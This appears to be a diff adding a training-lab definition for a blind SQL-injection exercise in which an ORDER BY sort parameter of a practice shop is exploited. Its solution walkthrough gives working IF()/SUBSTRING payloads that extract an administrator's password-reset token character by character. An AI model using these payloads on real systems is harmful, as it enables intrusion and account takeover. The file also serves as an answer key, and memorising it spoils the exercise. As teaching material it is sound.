@@ -1,0 +1,90 @@
+# BLD-03 — Sorting order history
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: BLD-03
+order: 14
+title: Sorting order history
+category: blind
+difficulty: Advanced
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: Inject into ORDER BY and read the answer from the order of rows.
+scenario: Order history can be sorted by date or total. The sort key is put directly into ORDER BY; errors show
+  a generic page and no data is ever printed from your expression.
+objective: 'Sign in to the shop as the user <code>administrator</code>. The administrator''s password is random
+  and never shown, but there is a pending password-reset request for that account: its token is stored in the <code>password_resets</code>
+  table (columns <code>user_id</code>, <code>token</code>, <code>expires_at</code>, <code>used_at</code>; the administrator
+  is <code>users.id = 1</code>). Recover the token, open <code>/account/reset-password?token=…</code>, choose a
+  new password and sign in.'
+application:
+  feature: orders.history
+  feature_name: Order history sorting
+  route: GET /account/orders
+  parameter: sort (query string)
+  query_context: Expression in ORDER BY (cannot be parameterised)
+  verbose_errors: false
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator
+    in this lab instance completes the lab.
+prerequisites:
+- Sign in as the customer below (they have several orders).
+learning_objectives:
+- Recognise ORDER BY injection.
+- Build an oracle from sort order with <code>IF()</code>/<code>CASE</code>.
+- Understand why identifiers need allow-lists rather than parameters.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer
+  you: true
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- Sort your orders and look at the <code>sort</code> parameter.
+- ORDER BY accepts any expression, including <code>IF(condition, a, b)</code>.
+- Sort by date when a condition is true and by total when it is false; compare the first row.
+solution:
+  walkthrough:
+  - text: Sign in as <code>casey.morgan</code>, open <em>Orders</em> and change the sort.
+    code: /account/orders?sort=placed_at&dir=desc
+  - text: 'Sort by date when a condition holds and by total otherwise:'
+    code: |-
+      /account/orders?sort=IF(1=1,o.placed_at,o.grand_total)&dir=desc   → newest first
+      /account/orders?sort=IF(1=2,o.placed_at,o.grand_total)&dir=desc   → largest first
+  - text: 'Ask about the token one character at a time:'
+    code: /account/orders?sort=IF(SUBSTRING((SELECT+token+FROM+password_resets+WHERE+user_id=1+AND+used_at+IS+NULL+LIMIT+1),1,1)='a',o.placed_at,o.grand_total)&dir=desc
+  - text: Use the recovered token at <code>/account/reset-password?token=…</code> and sign in as <code>administrator</code>.
+      Solved.
+source_to_sink:
+- 'Source: sort (query string) — sent to GET /account/orders.'
+- 'Feature: Order history sorting.'
+- While this lab runs in vulnerable mode the shop dispatches to history(); otherwise the parameterised history()
+  runs.
+- 'Sink: the value is concatenated into the SQL text (Expression in ORDER BY (cannot be parameterised)) and executed
+  by Database.raw() on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: An authenticated session exists in this lab instance for the administrator account.'
+root_cause: The application builds its SQL statement by inserting sort directly into the query text, so quotes,
+  comments and keywords in the input change the statement's structure instead of being treated as data. ORDER BY
+  takes an expression, so the sort key is executed as SQL. Identifiers and sort expressions cannot be bound as driver
+  parameters at all.
+remediation: 'The secure version maps the sort key through an allow-list of known columns. Keep the SQL text fixed
+  and pass every value as a driver parameter (%s placeholders), as history() does. Defence in depth: a least-privilege
+  database account per application, statement timeouts and generic error pages.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-BLD-03
+  vulnerable: nexamart.storefront.vulnerable.orders.history
+  secure: nexamart.storefront.repositories.orders.history
+regression_test: tests/test_labs.py::x_bld03
